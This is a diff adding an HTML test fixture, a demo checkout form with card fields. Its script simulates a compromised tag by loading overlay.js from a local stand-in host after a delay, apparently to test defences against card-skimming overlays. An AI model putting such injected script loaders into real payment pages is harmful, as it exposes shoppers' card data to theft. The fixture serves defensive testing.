@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>DEMO checkout with a mock overlay</title>
+<link rel="stylesheet" href="demo.css">
+<h1>DEMO checkout (test fixture, nothing is sent)</h1>
+<form id="checkout" onsubmit="return false">
+  <input autocomplete="cc-number" placeholder="Card number">
+  <input autocomplete="cc-exp" placeholder="MM/YY">
+  <input autocomplete="cc-csc" placeholder="CVV">
+</form>
+<script>
+  // Stands in for a compromised tag: pulls a script from another host.
+  const tag = document.createElement('script');
+  tag.src = `http://127.0.0.1:${location.port}/overlay.js?session=abc123`;
+  setTimeout(() => document.head.appendChild(tag), 300);
+</script>
